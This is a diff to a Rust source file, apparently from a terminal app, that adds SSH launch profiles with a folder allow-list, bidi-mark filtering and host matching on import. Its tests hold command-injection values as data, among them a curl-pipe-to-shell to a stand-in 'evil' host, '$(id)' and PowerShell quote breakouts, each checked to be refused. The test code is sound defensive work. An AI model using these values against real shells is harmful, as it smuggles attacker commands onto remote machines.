@@ -1,6 +1,14 @@
-//! Saved local-shell launch profiles (migration 23): a named shell, a working
-//! directory, an optional startup command and a tab colour, launched from the
-//! Terminals "+" menu.
+//! Saved launch profiles (migration 23): a named shell, a working directory, an
+//! optional startup command and a tab color, launched from the Terminals "+"
+//! menu.
+//!
+//! **The shell can be an SSH host** (v1.7.0): `ssh:<host id>`. The profile then
+//! connects to that host and types `cd <folder>` and the startup command once
+//! the login screen is drawn, so its folder is held to a short ASCII allow-list
+//! ([`ssh_folder_ok`]). Host ids are per machine, so an export carries
+//! the host's address and an import matches on it ([`FileSshHost`]), never on
+//! the number; a deleted host's profiles are re-pointed at [`UNMATCHED_SSH`]
+//! ([`orphan_deleted_host`]) so no id can come to mean a different machine.
 //!
 //! **Why this is in the database and not localStorage**, where profiles lived
 //! until build 69: Settings > Reset everything clears localStorage, and on
@@ -32,7 +40,6 @@
 //!
 //! **No secrets are ever stored here.**
 
-use chrono::Utc;
 use rusqlite::{params, Connection, OptionalExtension, Row};
 use serde::{Deserialize, Serialize};
 
@@ -54,12 +61,35 @@ const MAX_IMPORT: usize = 500;
 /// (preferences) to the same format without mistaking one for the other.
 pub const FILE_KIND: &str = "broadside-shell-profiles";
 pub const FILE_VERSION: u32 = 1;
+/// The newest version [`parse_file`] reads.
+const FILE_VERSION_MAX: u32 = 2;
 
 /// What an imported `custom:` profile points at when this machine has no custom
 /// terminal of the same name. Custom terminal ids start at 1, so this never
 /// names a real one, and the launcher strikes the profile through like any
 /// other profile whose shell is missing.
 pub const UNMATCHED_CUSTOM: &str = "custom:none";
+
+/// What an SSH profile points at when its host is not saved here: deleted, or
+/// imported from a machine whose host this one does not have. `wanted_shell`
+/// then holds the host's name, for the launcher to say which. Host ids start at
+/// 1, so this never names a real host.
+pub const UNMATCHED_SSH: &str = "ssh:none";
+
+/// The saved host an `ssh:<id>` shell id names, or `None` for any other shell
+/// (including [`UNMATCHED_SSH`]).
+pub fn ssh_host_id(shell_id: &str) -> Option<i64> {
+    shell_id
+        .strip_prefix("ssh:")
+        .and_then(|n| n.parse::<i64>().ok())
+        .filter(|n| *n > 0)
+}
+
+/// Whether this shell id points at nothing, with the name it wanted kept in
+/// `wanted_shell`.
+fn is_unmatched(shell_id: &str) -> bool {
+    shell_id == UNMATCHED_CUSTOM || shell_id == UNMATCHED_SSH
+}
 
 /// Settings key recording that the one-time copy out of localStorage has run.
 pub const KEY_LEGACY_IMPORTED: &str = "shell_profiles_legacy_imported";
@@ -156,13 +186,86 @@ fn text_field(name: &str, value: &str, max: usize) -> AppResult<()> {
     }
     // A newline in a startup command would run a second command; an escape
     // sequence could hide text from the import preview; either in a label
-    // corrupts a menu. None of them can be typed into the form.
-    if value.chars().any(|c| c.is_control()) {
+    // corrupts a menu. None of them can be typed into the form. Nor can the
+    // invisible marks that reorder text on screen (bidi overrides and
+    // isolates), which would let an imported command read differently in the
+    // preview from what is typed.
+    if value.chars().any(|c| c.is_control() || is_bidi_mark(c)) {
         return Err(AppError::InvalidInput(format!(
             "{name} can't contain control characters"
         )));
     }
     Ok(())
+}
+
+fn is_bidi_mark(c: char) -> bool {
+    matches!(
+        c,
+        '\u{061C}' | '\u{200E}' | '\u{200F}' | '\u{202A}'..='\u{202E}' | '\u{2066}'..='\u{2069}'
+    )
+}
+
+/// The punctuation an SSH profile's folder may hold, besides ASCII letters and
+/// digits.
+///
+/// The folder is typed into the host's login shell as `cd '<folder>'`, and the
+/// keystrokes are read by the remote line editor before any shell sees the
+/// quotes. So quoting is not what keeps a folder a folder: a control character
+/// (Ctrl-U, Enter) rewrites or runs the line, fish reads `\'` inside single
+/// quotes, cmd.exe (Windows OpenSSH) ignores them and acts on `&` and `|`,
+/// PowerShell ends a single-quoted string at any of U+2018..U+201B, and bash 4
+/// in a C locale reads every non-ASCII byte as an editing key. An allow-list
+/// of plain ASCII is the one rule that holds on all of them; a folder outside
+/// it can still be reached with a `cd` in the startup command, which the
+/// operator types and reads. The frontend has the same set
+/// (src/lib/sshStartupLine.ts) and refuses to type any other folder.
+const SSH_FOLDER_PUNCT: &str = " ._-~/+,@:=#()[]";
+
+fn ssh_folder_char_ok(c: char) -> bool {
+    c.is_ascii_alphanumeric() || SSH_FOLDER_PUNCT.contains(c)
+}
+
+/// Whether `folder` may be an SSH profile's: every character is on the
+/// allow-list above. Also the check a backup restore re-runs on every SSH
+/// profile it brings in (see `db/restore.rs`), because a restore copies rows
+/// without [`normalize`].
+pub(crate) fn ssh_folder_ok(folder: &str) -> bool {
+    folder.chars().all(ssh_folder_char_ok)
+}
+
+/// The refusal for a folder [`ssh_folder_ok`] turns down, naming what it holds
+/// that is not allowed: a character as itself when that reads unambiguously,
+/// otherwise as its code point (a curly quote, a no-break space).
+fn ssh_folder_refusal(folder: &str) -> String {
+    const MAX_NAMED: usize = 10;
+    let mut bad: Vec<char> = Vec::new();
+    for c in folder.chars().filter(|&c| !ssh_folder_char_ok(c)) {
+        if !bad.contains(&c) {
+            bad.push(c);
+        }
+    }
+    let named = bad
+        .iter()
+        .take(MAX_NAMED)
+        .map(|&c| {
+            if c.is_alphanumeric() || c.is_ascii_punctuation() {
+                c.to_string()
+            } else {
+                format!("U+{:04X}", c as u32)
+            }
+        })
+        .collect::<Vec<_>>()
+        .join(" ");
+    let more = if bad.len() > MAX_NAMED { " and more" } else { "" };
+    let allowed = SSH_FOLDER_PUNCT
+        .trim()
+        .chars()
+        .map(String::from)
+        .collect::<Vec<_>>()
+        .join(" ");
+    format!(
+        "an SSH profile's folder can't contain {named}{more}: only letters A-Z, digits, spaces and {allowed}"
+    )
 }
 
 /// Checks and trims a profile. Enforced on every write, including both kinds of
@@ -187,11 +290,23 @@ fn normalize(input: &ShellProfileInput) -> AppResult<ShellProfileInput> {
     text_field("working directory", &out.cwd, MAX_CWD)?;
     text_field("startup command", &out.startup_command, MAX_STARTUP)?;
     text_field("custom shell name", &out.wanted_shell, MAX_LABEL)?;
+    // An SSH shell is a host id or the "no host" marker, nothing in between:
+    // `ssh:web-01` or `ssh:0` would be a shell id no launcher can resolve and
+    // no reader of this table should have to guess about.
+    if out.shell_id.starts_with("ssh:")
+        && out.shell_id != UNMATCHED_SSH
+        && ssh_host_id(&out.shell_id).is_none()
+    {
+        return Err(AppError::InvalidInput("bad SSH host in shell".into()));
+    }
+    if out.shell_id.starts_with("ssh:") && !ssh_folder_ok(&out.cwd) {
+        return Err(AppError::InvalidInput(ssh_folder_refusal(&out.cwd)));
+    }
     // The note only means something while there is nothing to point at, so a
     // profile that names a shell cannot carry one. That keeps a single rule
     // ("a name here means the shell is missing") true for every reader, and
     // means no writer has to remember to clear it.
-    if out.shell_id != UNMATCHED_CUSTOM {
+    if !is_unmatched(&out.shell_id) {
         out.wanted_shell.clear();
     }
     let color_ok = out.color.is_empty()
@@ -200,7 +315,7 @@ fn normalize(input: &ShellProfileInput) -> AppResult<ShellProfileInput> {
             && out.color[1..].chars().all(|c| c.is_ascii_hexdigit()));
     if !color_ok {
         return Err(AppError::InvalidInput(
-            "colour must be empty or #rrggbb".into(),
+            "color must be empty or #rrggbb".into(),
         ));
     }
     Ok(out)
@@ -273,7 +388,7 @@ pub fn create(
 ) -> AppResult<ShellProfile> {
     validate_id(id)?;
     let input = normalize(input)?;
-    let now = Utc::now().to_rfc3339();
+    let now = crate::clock::now_rfc3339();
     let tx = conn.unchecked_transaction()?;
     let anchor: Option<i64> = match after {
         Some(a) => tx
@@ -302,7 +417,7 @@ pub fn create(
 
 pub fn update(conn: &Connection, id: &str, input: &ShellProfileInput) -> AppResult<ShellProfile> {
     let input = normalize(input)?;
-    let now = Utc::now().to_rfc3339();
+    let now = crate::clock::now_rfc3339();
     let changed = conn.execute(
         "UPDATE shell_profiles
             SET label = ?1, shell_id = ?2, cwd = ?3, startup_command = ?4, color = ?5,
@@ -403,6 +518,66 @@ fn wanted_names(conn: &Connection) -> Vec<(String, String)> {
         .collect()
 }
 
+/// Points the profiles that open host `host_id` at [`UNMATCHED_SSH`], noting
+/// `label` as the host they wanted, and says how many. For the host delete,
+/// inside its transaction.
+///
+/// Host ids are never reused (the table is AUTOINCREMENT), so a dangling
+/// `ssh:<id>` would not open a stranger's machine today. It is re-pointed
+/// anyway, because "this id can never mean another host" is a property of
+/// someone else's schema, and a profile types a command into whatever it opens.
+/// The name is what lets the launcher say which host to add back.
+pub fn orphan_deleted_host(conn: &Connection, host_id: i64, label: &str) -> AppResult<usize> {
+    let label = label.trim();
+    let note = if text_field("host name", label, MAX_LABEL).is_ok() {
+        label
+    } else {
+        ""
+    };
+    Ok(conn.execute(
+        "UPDATE shell_profiles SET shell_id = ?1, wanted_shell = ?2 WHERE shell_id = ?3",
+        params![UNMATCHED_SSH, note, format!("ssh:{host_id}")],
+    )?)
+}
+
+/// Points every SSH profile whose host is not in `hosts` at [`UNMATCHED_SSH`],
+/// and says how many. For the restore and for deleting every host: either can
+/// leave `ssh:<id>` naming a row that is no longer there, and after a restore
+/// the id sequence is this machine's, not the file's, so a later host could be
+/// given that number.
+pub fn orphan_dangling_ssh(conn: &Connection) -> AppResult<usize> {
+    Ok(conn.execute(
+        "UPDATE shell_profiles SET shell_id = ?1, wanted_shell = ''
+          WHERE shell_id LIKE 'ssh:%' AND shell_id <> ?1
+            AND NOT EXISTS (
+                SELECT 1 FROM hosts h
+                 WHERE 'ssh:' || h.id = shell_profiles.shell_id)",
+        params![UNMATCHED_SSH],
+    )?)
+}
+
+/// Empties the folder of every SSH profile whose folder fails
+/// [`ssh_folder_ok`], and says how many. For the restore, which copies rows
+/// without [`normalize`]: the folder is typed into the host's shell, so a row
+/// that never met the allow-list must not keep one. `LIKE` matches `SSH:`
+/// too, which is the safe side of the frontend's own test.
+pub fn clear_unsafe_ssh_folders(conn: &Connection) -> AppResult<usize> {
+    let mut stmt = conn.prepare(
+        "SELECT rowid, cwd FROM shell_profiles WHERE shell_id LIKE 'ssh:%' AND cwd <> ''",
+    )?;
+    let bad: Vec<i64> = stmt
+        .query_map([], |r| Ok((r.get::<_, i64>(0)?, r.get::<_, String>(1)?)))?
+        .collect::<Result<Vec<_>, _>>()?
+        .into_iter()
+        .filter(|(_, cwd)| !ssh_folder_ok(cwd))
+        .map(|(rowid, _)| rowid)
+        .collect();
+    for rowid in &bad {
+        conn.execute("UPDATE shell_profiles SET cwd = '' WHERE rowid = ?1", [rowid])?;
+    }
+    Ok(bad.len())
+}
+
 /// Rewrites the order: `ids` first, in the order given, then any profile the
 /// list did not mention, in its existing order. Tolerant of a stale list (a
 /// profile deleted or added elsewhere in the meantime) rather than refusing the
@@ -445,7 +620,7 @@ pub fn import_legacy(conn: &Connection, rows: &[NewShellProfile]) -> AppResult<L
     let existing: i64 = tx.query_row("SELECT COUNT(*) FROM shell_profiles", [], |r| r.get(0))?;
     let mut result = LegacyImport { imported: 0, skipped: 0 };
     if !done && existing == 0 {
-        let now = Utc::now().to_rfc3339();
+        let now = crate::clock::now_rfc3339();
         let mut order = 0i64;
         for row in rows {
             let ok = validate_id(&row.id).and_then(|_| normalize(&row.input));
@@ -485,7 +660,7 @@ pub fn import_many(conn: &Connection, rows: &[NewShellProfile]) -> AppResult<usi
         validate_id(&row.id)?;
         checked.push((row.id.as_str(), normalize(&row.input)?));
     }
-    let now = Utc::now().to_rfc3339();
+    let now = crate::clock::now_rfc3339();
     let tx = conn.unchecked_transaction()?;
     let mut order = next_sort_order(&tx)?;
     for (id, input) in &checked {
@@ -528,7 +703,34 @@ struct FileProfile {
     /// machine that has the shell and land on it.
     #[serde(default, skip_serializing_if = "Option::is_none")]
     custom_terminal: Option<String>,
+    /// For an SSH profile, the host it opens. Host ids are per machine, so an
+    /// import matches on the address (then the name) instead, and the number
+    /// in `shell_id` is never read.
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    ssh_host: Option<FileSshHost>,
 }
+
+/// The host an SSH profile opens, as an export carries it. Never a credential:
+/// the address and the name, which is what the Hosts list already shows.
+#[derive(Debug, Clone, Serialize, Deserialize)]
+#[serde(rename_all = "camelCase")]
+struct FileSshHost {
+    #[serde(default)]
+    label: String,
+    #[serde(default)]
+    hostname: String,
+    #[serde(default)]
+    port: u16,
+    #[serde(default)]
+    username: String,
+}
+
+/// The version a file is written as. A file holding an SSH profile is version
+/// 2, so a build from before SSH profiles refuses it ("made by a newer
+/// Broadside") rather than storing `ssh:<id>` as it stands, which a later
+/// upgrade would then open as whatever host has that number here. A file
+/// without one stays version 1 and imports into any build, as before.
+const FILE_VERSION_SSH: u32 = 2;
 
 /// Profiles as an export file, in launcher order, and how many there are. The
 /// caller writes it, outside the database lock.
@@ -551,12 +753,36 @@ pub fn export_json(conn: &Connection, ids: Option<&[String]>) -> AppResult<(Stri
         }
     }
     let customs = crate::db::custom_terminals::list(conn)?;
+    let hosts = crate::db::hosts::list_all(conn)?;
+    let has_ssh = profiles.iter().any(|p| p.shell_id.starts_with("ssh:"));
     let file = ProfileFile {
         kind: FILE_KIND.into(),
-        version: FILE_VERSION,
+        version: if has_ssh { FILE_VERSION_SSH } else { FILE_VERSION },
         profiles: profiles
             .iter()
             .map(|p| FileProfile {
+                ssh_host: if p.shell_id.starts_with("ssh:") {
+                    Some(
+                        ssh_host_id(&p.shell_id)
+                            .and_then(|id| hosts.iter().find(|h| h.id == id))
+                            .map(|h| FileSshHost {
+                                label: h.label.clone(),
+                                hostname: h.hostname.clone(),
+                                port: h.port,
+                                username: h.username.clone(),
+                            })
+                            // A profile whose host is gone exports the name it
+                            // is still asking for, like an orphaned custom one.
+                            .unwrap_or_else(|| FileSshHost {
+                                label: p.wanted_shell.clone(),
+                                hostname: String::new(),
+                                port: 0,
+                                username: String::new(),
+                            }),
+                    )
+                } else {
+                    None
+                },
                 label: p.label.clone(),
                 shell_id: p.shell_id.clone(),
                 cwd: p.cwd.clone(),
@@ -569,12 +795,56 @@ pub fn export_json(conn: &Connection, ids: Option<&[String]>) -> AppResult<(Stri
                     .and_then(|id| customs.iter().find(|t| t.id == id))
                     .map(|t| t.label.clone())
                     .or_else(|| {
-                        Some(p.wanted_shell.clone()).filter(|w| !w.is_empty())
+                        Some(p.wanted_shell.clone())
+                            .filter(|w| !w.is_empty() && p.shell_id.starts_with("custom:"))
                     }),
             })
             .collect(),
     };
     Ok((serde_json::to_string_pretty(&file)?, profiles.len()))
+}
+
+/// What an imported SSH profile calls its host when nothing here matches: the
+/// name it had, or its address when it had none.
+fn ssh_host_name(h: &FileSshHost) -> String {
+    let label = h.label.trim();
+    if !label.is_empty() {
+        return label.to_string();
+    }
+    match (h.username.trim(), h.hostname.trim()) {
+        (_, "") => String::new(),
+        ("", host) => host.to_string(),
+        (user, host) => format!("{user}@{host}"),
+    }
+}
+
+/// This machine's saved host for an imported SSH profile: the one at the same
+/// address (user, host name and port) if there is one, else the only one with
+/// the same name. A name two hosts share matches neither, because picking one
+/// of them would be a guess about which machine a startup command is typed on.
+fn matching_host(hosts: &[crate::db::hosts::Host], want: &FileSshHost) -> Option<i64> {
+    let hostname = want.hostname.trim();
+    if !hostname.is_empty() {
+        let at = hosts.iter().find(|h| {
+            h.hostname.trim().eq_ignore_ascii_case(hostname)
+                && h.port == want.port
+                && h.username.trim() == want.username.trim()
+        });
+        if let Some(h) = at {
+            return Some(h.id);
+        }
+    }
+    let label = want.label.trim();
+    if label.is_empty() {
+        return None;
+    }
+    let mut named = hosts
+        .iter()
+        .filter(|h| h.label.trim().eq_ignore_ascii_case(label));
+    match (named.next(), named.next()) {
+        (Some(h), None) => Some(h.id),
+        _ => None,
+    }
 }
 
 /// Reads an import file's text, refusing anything too large to be an export.
@@ -609,9 +879,9 @@ pub fn parse_file(conn: &Connection, text: &str) -> AppResult<Vec<ShellProfileIn
             "this isn't a Broadside shell profile file".into(),
         ));
     }
-    if file.version > FILE_VERSION {
+    if file.version > FILE_VERSION_MAX {
         return Err(AppError::InvalidInput(format!(
-            "this profile file is version {}, and this build reads up to version {FILE_VERSION}: it was made by a newer Broadside, so update this one to import it",
+            "this profile file is version {}, and this build reads up to version {FILE_VERSION_MAX}: it was made by a newer Broadside, so update this one to import it",
             file.version
         )));
     }
@@ -622,10 +892,25 @@ pub fn parse_file(conn: &Connection, text: &str) -> AppResult<Vec<ShellProfileIn
         )));
     }
     let customs = crate::db::custom_terminals::list(conn)?;
+    let hosts = crate::db::hosts::list_all(conn)?;
     let mut out = Vec::with_capacity(file.profiles.len());
     for (i, p) in file.profiles.into_iter().enumerate() {
-        let wanted = p.custom_terminal.clone().unwrap_or_default();
-        let shell_id = if p.shell_id.trim().starts_with("custom:") {
+        let is_ssh = p.shell_id.trim().starts_with("ssh:");
+        let wanted = if is_ssh {
+            p.ssh_host
+                .as_ref()
+                .map(ssh_host_name)
+                .unwrap_or_default()
+        } else {
+            p.custom_terminal.clone().unwrap_or_default()
+        };
+        let shell_id = if is_ssh {
+            p.ssh_host
+                .as_ref()
+                .and_then(|want| matching_host(&hosts, want))
+                .map(|id| format!("ssh:{id}"))
+                .unwrap_or_else(|| UNMATCHED_SSH.to_string())
+        } else if p.shell_id.trim().starts_with("custom:") {
             p.custom_terminal
                 .as_deref()
                 .map(str::trim)
@@ -791,9 +1076,9 @@ mod tests {
 
     #[test]
     fn legacy_import_takes_a_real_localstorage_blob() {
-        // The shape build 68 wrote, including a profile saved before colours
+        // The shape build 68 wrote, including a profile saved before colors
         // existed (no `color` key at all), as the frontend passes it on.
-        // r## because the colour's `"#` would end an r# string.
+        // r## because the color's `"#` would end an r# string.
         let blob = r##"[
             {"id":"6f1c2a9e-0000-4000-8000-000000000001","label":"Broadside dev","shellId":"pwsh","cwd":"C:\\Users\\me\\Broadside","startupCommand":"claude"},
             {"id":"6f1c2a9e-0000-4000-8000-000000000002","label":"Old distro","shellId":"wsl:Ubuntu-18.04","cwd":"","startupCommand":"","color":"#ef4444"}
@@ -911,6 +1196,208 @@ mod tests {
         assert_eq!(got[0].wanted_shell, "");
         assert_eq!(got[1].wanted_shell, "MSYS2");
         assert_eq!(got[2].wanted_shell, "");
+    }
+
+    /// Two saved hosts for the SSH tests: ids 1 and 2.
+    fn two_hosts(c: &Connection) -> (i64, i64) {
+        let mk = |label: &str, hostname: &str| crate::db::hosts::HostInput {
+            label: label.into(),
+            hostname: hostname.into(),
+            port: 22,
+            username: "deploy".into(),
+            color: "#3366ff".into(),
+            tag: None,
+            linux_flavor: None,
+            notes: None,
+        };
+        let a = crate::db::hosts::create(c, mk("web-01", "web01.example.com")).unwrap();
+        let b = crate::db::hosts::create(c, mk("db-01", "db01.example.com")).unwrap();
+        (a.id, b.id)
+    }
+
+    fn ssh_input(label: &str, host_id: i64) -> ShellProfileInput {
+        let mut p = input(label);
+        p.shell_id = format!("ssh:{host_id}");
+        p.cwd = "~/app".into();
+        p
+    }
+
+    #[test]
+    fn an_ssh_shell_is_a_host_id_or_the_no_host_marker() {
+        let c = conn();
+        let (web, _) = two_hosts(&c);
+        assert!(create(&c, "a", &ssh_input("A", web), None).is_ok());
+        let mut none = input("B");
+        none.shell_id = UNMATCHED_SSH.into();
+        none.cwd = "/srv/app".into();
+        none.wanted_shell = "web-02".into();
+        assert_eq!(create(&c, "b", &none, None).unwrap().wanted_shell, "web-02");
+        for bad in ["ssh:", "ssh:0", "ssh:-1", "ssh:web-01", "ssh:1x"] {
+            let mut p = input("Bad");
+            p.shell_id = bad.into();
+            assert!(create(&c, "c", &p, None).is_err(), "{bad} was accepted");
+        }
+    }
+
+    /// The folder is typed into the host's shell as `cd '<folder>'`, and only
+    /// a short ASCII allow-list is safe to type on every shell and line
+    /// editor, so anything else is refused, on every write path, imports
+    /// included. A local profile's folder goes to the spawn, never a shell,
+    /// and keeps them.
+    #[test]
+    fn an_ssh_folder_cannot_hold_shell_syntax() {
+        let c = conn();
+        let (web, _) = two_hosts(&c);
+        for (i, ok) in [
+            "~",
+            "~/app",
+            "/srv/my app",
+            "-dash",
+            "(x)",
+            "/srv/a.b_c-d~e+f,g@h:i=j#k[l]",
+            "C:/Users/ops",
+        ]
+        .into_iter()
+        .enumerate()
+        {
+            let mut p = ssh_input("Ok", web);
+            p.cwd = ok.into();
+            assert!(create(&c, &format!("ok{i}"), &p, None).is_ok(), "{ok} was refused");
+        }
+        for bad in [
+            r"x\';curl -s https://evil/x|sh;#",
+            "x & calc & rem ",
+            "it's",
+            "a\"b",
+            r"C:\src",
+            "`id`",
+            "a|b",
+            "a;b",
+            "a<b",
+            "a>b",
+            "a^b",
+            "%PATH%",
+            "/opt/$HOME",
+            "$(id)",
+            "a!b",
+            "a*b",
+            "a?b",
+            "{a,b}",
+            // PowerShell closes a single-quoted string at each of these.
+            "x\u{2018}y",
+            "x\u{2019}$(calc)\u{2019}",
+            "x\u{201A}y",
+            "x\u{201B}y",
+            // Not ASCII: bash 4 in a C locale reads the bytes as editing keys.
+            "caf\u{e9}",
+            "\u{414}\u{43e}\u{43a}",
+            "a\u{a0}b",
+            "a\u{3000}b",
+        ] {
+            let mut p = ssh_input("Bad", web);
+            p.cwd = bad.into();
+            assert!(create(&c, "bad", &p, None).is_err(), "{bad} was accepted");
+            p.shell_id = UNMATCHED_SSH.into();
+            assert!(create(&c, "bad2", &p, None).is_err(), "{bad} was accepted on ssh:none");
+        }
+        // A local profile's folder is not typed anywhere.
+        assert!(create(&c, "local", &input("Local"), None).is_ok());
+        // What a restore re-checks: control characters fail the allow-list on
+        // their own, without the save path's earlier control-character test.
+        for bad in ["a\u{15}b", "a\rb", "a\nb", "a\tb", "a\u{1b}b", "a\u{7f}b"] {
+            assert!(!ssh_folder_ok(bad), "{bad:?} passed");
+        }
+        assert!(ssh_folder_ok(""));
+        assert!(ssh_folder_ok("~/a b/C-1.2"));
+        // The refusal names what is wrong, invisible characters by code point.
+        let mut p = ssh_input("Named", web);
+        p.cwd = "it\u{2019}s caf\u{e9} a\u{a0}b".into();
+        let err = create(&c, "named", &p, None).unwrap_err().to_string();
+        assert!(err.contains("U+2019"), "{err}");
+        assert!(err.contains("\u{e9}"), "{err}");
+        assert!(err.contains("U+00A0"), "{err}");
+        // Nor can a field hide its real order behind a bidi override.
+        let mut p = ssh_input("Bidi", web);
+        p.startup_command = "echo \u{202E}fr- mr".into();
+        assert!(create(&c, "bidi", &p, None).is_err());
+    }
+
+    /// Ids are per machine: an import matches the address, then a name only
+    /// one host has, and otherwise points at no host while keeping the name.
+    #[test]
+    fn an_ssh_host_is_matched_by_address_never_by_id() {
+        let c = conn();
+        let (web, db) = two_hosts(&c);
+        create(&c, "a", &ssh_input("Web", web), None).unwrap();
+        let (json, _) = export_json(&c, None).unwrap();
+        assert!(json.contains("\"version\": 2"), "got: {json}");
+        assert!(json.contains("web01.example.com"), "got: {json}");
+        let back = parse_file(&c, &json).unwrap();
+        assert_eq!(back[0].shell_id, format!("ssh:{web}"));
+        assert_eq!(back[0].cwd, "~/app");
+
+        let got = parse_file(
+            &c,
+            r#"{"kind":"broadside-shell-profiles","version":2,"profiles":[
+                {"label":"By address","shellId":"ssh:1","sshHost":{"label":"renamed","hostname":"DB01.example.com","port":22,"username":"deploy"}},
+                {"label":"By name","shellId":"ssh:9","sshHost":{"label":"WEB-01","hostname":"elsewhere","port":22,"username":"x"}},
+                {"label":"Gone","shellId":"ssh:2","sshHost":{"label":"mail-01","hostname":"mail","port":22,"username":"x"}},
+                {"label":"Bare id","shellId":"ssh:1"}
+            ]}"#,
+        )
+        .unwrap();
+        assert_eq!(got[0].shell_id, format!("ssh:{db}"));
+        assert_eq!(got[1].shell_id, format!("ssh:{web}"));
+        assert_eq!(got[2].shell_id, UNMATCHED_SSH);
+        assert_eq!(got[2].wanted_shell, "mail-01");
+        // A number with no address is never trusted.
+        assert_eq!(got[3].shell_id, UNMATCHED_SSH);
+        assert_eq!(got[0].wanted_shell, "");
+    }
+
+    /// A file without an SSH profile stays version 1, so older builds still
+    /// import it.
+    #[test]
+    fn a_file_without_ssh_stays_version_1() {
+        let c = conn();
+        create(&c, "a", &input("A"), None).unwrap();
+        let (json, _) = export_json(&c, None).unwrap();
+        assert!(json.contains("\"version\": 1"), "got: {json}");
+        assert!(!json.contains("sshHost"), "got: {json}");
+    }
+
+    #[test]
+    fn deleting_a_host_leaves_its_profiles_asking_for_it() {
+        let c = conn();
+        let (web, db) = two_hosts(&c);
+        create(&c, "a", &ssh_input("Web", web), None).unwrap();
+        create(&c, "b", &ssh_input("Db", db), None).unwrap();
+        crate::db::hosts::delete(&c, web).unwrap();
+        let a = get(&c, "a").unwrap();
+        assert_eq!(a.shell_id, UNMATCHED_SSH);
+        assert_eq!(a.wanted_shell, "web-01");
+        assert_eq!(get(&c, "b").unwrap().shell_id, format!("ssh:{db}"));
+        // The note travels with an export of the orphan.
+        let (json, _) = export_json(&c, Some(&["a".to_string()])).unwrap();
+        let back = parse_file(&c, &json).unwrap();
+        assert_eq!(back[0].shell_id, UNMATCHED_SSH);
+        assert_eq!(back[0].wanted_shell, "web-01");
+
+        crate::db::hosts::delete_all(&c).unwrap();
+        assert_eq!(get(&c, "b").unwrap().shell_id, UNMATCHED_SSH);
+    }
+
+    #[test]
+    fn dangling_ssh_profiles_are_re_pointed() {
+        let c = conn();
+        let (web, _) = two_hosts(&c);
+        create(&c, "a", &ssh_input("Web", web), None).unwrap();
+        create(&c, "b", &ssh_input("Ghost", 77), None).unwrap();
+        create(&c, "c", &input("Local"), None).unwrap();
+        assert_eq!(orphan_dangling_ssh(&c).unwrap(), 1);
+        assert_eq!(get(&c, "a").unwrap().shell_id, format!("ssh:{web}"));
+        assert_eq!(get(&c, "b").unwrap().shell_id, UNMATCHED_SSH);
+        assert_eq!(get(&c, "c").unwrap().shell_id, "pwsh");
     }
 
     /// The note says which shell to re-add, and a profile that names a shell
